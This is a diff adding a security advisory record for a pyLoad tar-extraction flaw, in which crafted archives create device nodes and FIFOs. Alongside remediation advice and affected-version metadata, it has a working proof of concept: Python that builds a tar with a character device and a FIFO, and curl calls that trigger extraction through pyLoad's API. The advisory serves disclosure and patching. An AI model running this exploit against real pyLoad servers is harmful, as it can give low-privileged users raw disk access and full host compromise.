@@ -1,0 +1,243 @@
+advisory_id: GHSA-fr26-jjhm-638c
+datasource_id: github_osv/GHSA-fr26-jjhm-638c
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-fr26-jjhm-638c/GHSA-fr26-jjhm-638c.json
+aliases:
+  - CVE-2026-123815
+summary: |
+  pyLoad: Tar extraction creates device nodes and FIFOs (member types not filtered; tarfile extractall without filter=)
+  ### Summary
+
+  `UnTar._safe_extractall` — the hardening added for GHSA-mvwx-582f-56r7 — validates member
+  **names** and symlink/hardlink **targets**, but never checks member **types**, and calls
+  `tarfile.extractall` without a `filter=`. On Python < 3.14 the default extraction filter is
+  `fully_trusted`, so a crafted tar containing device or FIFO entries makes pyLoad create
+  them on disk. When pyLoad runs as root (the official Docker deployment), a block-device
+  member grants raw disk access — full host compromise — reachable by any low-privileged user
+  who can trigger archive extraction (ADD to supply an archive, STATUS to invoke
+  `ExtractArchive.extract_package`).
+
+  ### Details
+
+  ```python
+  # plugins/extractors/UnTar.py:69-79
+  for member in tar.getmembers():
+      if not is_within_directory(...) or <symlink/hardlink target checks>:   # names/links only
+          raise ArchiveError(...)
+  tar.extractall(path, members, numeric_owner=numeric_owner)   # no filter=
+  ```
+
+  No `member.isdev()` / `ischr()` / `isblk()` / `isfifo()` check exists, and the pre-validation
+  in `plugins/base/extractor.py:191-263` is likewise name-only. Python's tarfile only defaults
+  to a safe filter in 3.14; supported runtimes (3.9–3.13) honor `mknod` for euid=0 and create
+  FIFOs for any euid.
+
+  ### PoC
+
+  ```bash
+  BASE=http://127.0.0.1:8100
+  # craft a tar with: regular marker.txt + a CHRTYPE member (major=1,minor=3) + a FIFOTYPE member
+  python3 - <<'EOF'
+  import tarfile, io
+  t = tarfile.open('dev.bin','w')          # name it *.bin so UnTar (content-sniffed) claims it
+  t.addfile(tarfile.TarInfo('marker.txt'), io.BytesIO(b'MARKER'))
+  i = tarfile.TarInfo('nulldev'); i.type = tarfile.CHRTYPE; i.devmajor=1; i.devminor=3; i.mode=0o666
+  t.addfile(i)
+  f = tarfile.TarInfo('pipe'); f.type = tarfile.FIFOTYPE
+  t.addfile(f); t.close()
+  EOF
+
+  # as a low-priv user (ADD|STATUS): add a package, place the archive in its download folder,
+  # then trigger extraction
+  curl -s -X POST "$BASE/api/add_package" -b ed.jar -H "X-CSRFToken: $T" \
+    -H 'Content-Type: application/json' -d '{"name":"poc","links":["http://x/dev.bin"],"dest":1}'
+  curl -s -X POST "$BASE/api/service_call" -b ed.jar -H "X-CSRFToken: $T" \
+    -H 'Content-Type: application/json' \
+    -d '{"service_name":"ExtractArchive.extract_package","arguments":["<pid>"]}'
+
+  ls -l <extract dir>
+  # → crw-rw-rw- 1 root root 1, 3 nulldev      (character device created)
+  # → prw-r--r-- 1 root root     pipe          (FIFO created)
+  # → -rw-r--r-- 1 root root     marker.txt
+  ```
+
+  Negative control: the same flow with a `../evil` traversal member is rejected
+  (`ArchiveError: Attempted path traversal in archive`) and nothing is extracted — the
+  GHSA-mvwx name filter works; the gap is member-**type**-specific. (Note: when the 7z binary
+  is present, `.tar`-named files are claimed by SevenZip first by extension; the UnTar path is
+  reached via non-mapped names — as above — content-sniffed containers, or when 7z is
+  absent/fails.)
+
+  ### Impact
+
+  With pyLoad as root, a crafted archive can create block/character device nodes at arbitrary
+  paths (raw disk read/write → host compromise), plant FIFOs (process hangs, IPC confusion),
+  or set special bits; non-root deployments still get FIFOs and node entries in
+  user-accessible trees.
+
+  ### Remediation
+
+  In `_safe_extractall`, reject (or skip) every member that is not a regular file, directory,
+  or safe link — e.g. `member.isdev() or isfifo()` → `ArchiveError` — and pass
+  `filter="data"` (Python ≥ 3.12 supports it; backport the check for older runtimes). Apply
+  the same member-type validation in the pre-extraction validator so all extractors share it.
+
+  ### References
+
+  - GHSA-mvwx-582f-56r7 — the tar path-traversal fix this extends (names/links validated,
+    member types not).
+impacted_packages:
+  - purl: pkg:pypi/pyload-ng
+    affected_versions: vers:pypi/<=0.5.0b3.dev101
+    fixed_versions:
+    affected_packages:
+      - pkg:pypi/pyload-ng@0.5.0a5.dev528
+      - pkg:pypi/pyload-ng@0.5.0a5.dev532
+      - pkg:pypi/pyload-ng@0.5.0a5.dev535
+      - pkg:pypi/pyload-ng@0.5.0a5.dev536
+      - pkg:pypi/pyload-ng@0.5.0a5.dev537
+      - pkg:pypi/pyload-ng@0.5.0a5.dev539
+      - pkg:pypi/pyload-ng@0.5.0a5.dev540
+      - pkg:pypi/pyload-ng@0.5.0a5.dev545
+      - pkg:pypi/pyload-ng@0.5.0a5.dev562
+      - pkg:pypi/pyload-ng@0.5.0a5.dev564
+      - pkg:pypi/pyload-ng@0.5.0a5.dev565
+      - pkg:pypi/pyload-ng@0.5.0a6.dev570
+      - pkg:pypi/pyload-ng@0.5.0a6.dev578
+      - pkg:pypi/pyload-ng@0.5.0a6.dev587
+      - pkg:pypi/pyload-ng@0.5.0a7.dev596
+      - pkg:pypi/pyload-ng@0.5.0a8.dev602
+      - pkg:pypi/pyload-ng@0.5.0a9.dev615
+      - pkg:pypi/pyload-ng@0.5.0a9.dev629
+      - pkg:pypi/pyload-ng@0.5.0a9.dev632
+      - pkg:pypi/pyload-ng@0.5.0a9.dev641
+      - pkg:pypi/pyload-ng@0.5.0a9.dev643
+      - pkg:pypi/pyload-ng@0.5.0a9.dev655
+      - pkg:pypi/pyload-ng@0.5.0a9.dev806
+      - pkg:pypi/pyload-ng@0.5.0b1.dev1
+      - pkg:pypi/pyload-ng@0.5.0b1.dev2
+      - pkg:pypi/pyload-ng@0.5.0b1.dev3
+      - pkg:pypi/pyload-ng@0.5.0b1.dev4
+      - pkg:pypi/pyload-ng@0.5.0b1.dev5
+      - pkg:pypi/pyload-ng@0.5.0b2.dev9
+      - pkg:pypi/pyload-ng@0.5.0b2.dev10
+      - pkg:pypi/pyload-ng@0.5.0b2.dev11
+      - pkg:pypi/pyload-ng@0.5.0b2.dev12
+      - pkg:pypi/pyload-ng@0.5.0b3.dev13
+      - pkg:pypi/pyload-ng@0.5.0b3.dev14
+      - pkg:pypi/pyload-ng@0.5.0b3.dev17
+      - pkg:pypi/pyload-ng@0.5.0b3.dev18
+      - pkg:pypi/pyload-ng@0.5.0b3.dev19
+      - pkg:pypi/pyload-ng@0.5.0b3.dev20
+      - pkg:pypi/pyload-ng@0.5.0b3.dev21
+      - pkg:pypi/pyload-ng@0.5.0b3.dev22
+      - pkg:pypi/pyload-ng@0.5.0b3.dev24
+      - pkg:pypi/pyload-ng@0.5.0b3.dev26
+      - pkg:pypi/pyload-ng@0.5.0b3.dev27
+      - pkg:pypi/pyload-ng@0.5.0b3.dev28
+      - pkg:pypi/pyload-ng@0.5.0b3.dev29
+      - pkg:pypi/pyload-ng@0.5.0b3.dev30
+      - pkg:pypi/pyload-ng@0.5.0b3.dev31
+      - pkg:pypi/pyload-ng@0.5.0b3.dev32
+      - pkg:pypi/pyload-ng@0.5.0b3.dev33
+      - pkg:pypi/pyload-ng@0.5.0b3.dev34
+      - pkg:pypi/pyload-ng@0.5.0b3.dev35
+      - pkg:pypi/pyload-ng@0.5.0b3.dev38
+      - pkg:pypi/pyload-ng@0.5.0b3.dev39
+      - pkg:pypi/pyload-ng@0.5.0b3.dev40
+      - pkg:pypi/pyload-ng@0.5.0b3.dev41
+      - pkg:pypi/pyload-ng@0.5.0b3.dev42
+      - pkg:pypi/pyload-ng@0.5.0b3.dev43
+      - pkg:pypi/pyload-ng@0.5.0b3.dev44
+      - pkg:pypi/pyload-ng@0.5.0b3.dev45
+      - pkg:pypi/pyload-ng@0.5.0b3.dev46
+      - pkg:pypi/pyload-ng@0.5.0b3.dev47
+      - pkg:pypi/pyload-ng@0.5.0b3.dev48
+      - pkg:pypi/pyload-ng@0.5.0b3.dev49
+      - pkg:pypi/pyload-ng@0.5.0b3.dev50
+      - pkg:pypi/pyload-ng@0.5.0b3.dev51
+      - pkg:pypi/pyload-ng@0.5.0b3.dev52
+      - pkg:pypi/pyload-ng@0.5.0b3.dev53
+      - pkg:pypi/pyload-ng@0.5.0b3.dev54
+      - pkg:pypi/pyload-ng@0.5.0b3.dev57
+      - pkg:pypi/pyload-ng@0.5.0b3.dev60
+      - pkg:pypi/pyload-ng@0.5.0b3.dev62
+      - pkg:pypi/pyload-ng@0.5.0b3.dev64
+      - pkg:pypi/pyload-ng@0.5.0b3.dev65
+      - pkg:pypi/pyload-ng@0.5.0b3.dev66
+      - pkg:pypi/pyload-ng@0.5.0b3.dev67
+      - pkg:pypi/pyload-ng@0.5.0b3.dev68
+      - pkg:pypi/pyload-ng@0.5.0b3.dev69
+      - pkg:pypi/pyload-ng@0.5.0b3.dev70
+      - pkg:pypi/pyload-ng@0.5.0b3.dev71
+      - pkg:pypi/pyload-ng@0.5.0b3.dev72
+      - pkg:pypi/pyload-ng@0.5.0b3.dev73
+      - pkg:pypi/pyload-ng@0.5.0b3.dev74
+      - pkg:pypi/pyload-ng@0.5.0b3.dev75
+      - pkg:pypi/pyload-ng@0.5.0b3.dev76
+      - pkg:pypi/pyload-ng@0.5.0b3.dev77
+      - pkg:pypi/pyload-ng@0.5.0b3.dev78
+      - pkg:pypi/pyload-ng@0.5.0b3.dev79
+      - pkg:pypi/pyload-ng@0.5.0b3.dev80
+      - pkg:pypi/pyload-ng@0.5.0b3.dev81
+      - pkg:pypi/pyload-ng@0.5.0b3.dev82
+      - pkg:pypi/pyload-ng@0.5.0b3.dev85
+      - pkg:pypi/pyload-ng@0.5.0b3.dev87
+      - pkg:pypi/pyload-ng@0.5.0b3.dev88
+      - pkg:pypi/pyload-ng@0.5.0b3.dev89
+      - pkg:pypi/pyload-ng@0.5.0b3.dev90
+      - pkg:pypi/pyload-ng@0.5.0b3.dev91
+      - pkg:pypi/pyload-ng@0.5.0b3.dev92
+      - pkg:pypi/pyload-ng@0.5.0b3.dev93
+      - pkg:pypi/pyload-ng@0.5.0b3.dev94
+      - pkg:pypi/pyload-ng@0.5.0b3.dev95
+      - pkg:pypi/pyload-ng@0.5.0b3.dev96
+      - pkg:pypi/pyload-ng@0.5.0b3.dev97
+      - pkg:pypi/pyload-ng@0.5.0b3.dev98
+      - pkg:pypi/pyload-ng@0.5.0b3.dev99
+      - pkg:pypi/pyload-ng@0.5.0b3.dev100
+      - pkg:pypi/pyload-ng@0.5.0b3.dev101
+    fixed_packages: []
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/pyload/pyload
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/pyload/pyload
+        commit: 09eec1b431b6942a1917f094f2c77bfbf5637f60
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '7.7'
+    scoring_system: cvssv4
+    scoring_elements: CVSS:4.0/AV:N/AC:L/AT:P/PR:L/UI:N/VC:H/VI:H/VA:H/SC:N/SI:N/SA:N
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-fr26-jjhm-638c/GHSA-fr26-jjhm-638c.json
+  - score: HIGH
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-22
+references:
+  - url: https://github.com/pyload/pyload
+    reference_type:
+    reference_id:
+  - url: https://github.com/pyload/pyload/commit/09eec1b431b6942a1917f094f2c77bfbf5637f60
+    reference_type:
+    reference_id:
+  - url: https://github.com/pyload/pyload/security/advisories/GHSA-fr26-jjhm-638c
+    reference_type:
+    reference_id:
+exploits: []
+status: Published
+date_published: '2026-10-09 17:08:58+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '6.9'
+  risk_score: '3.5'
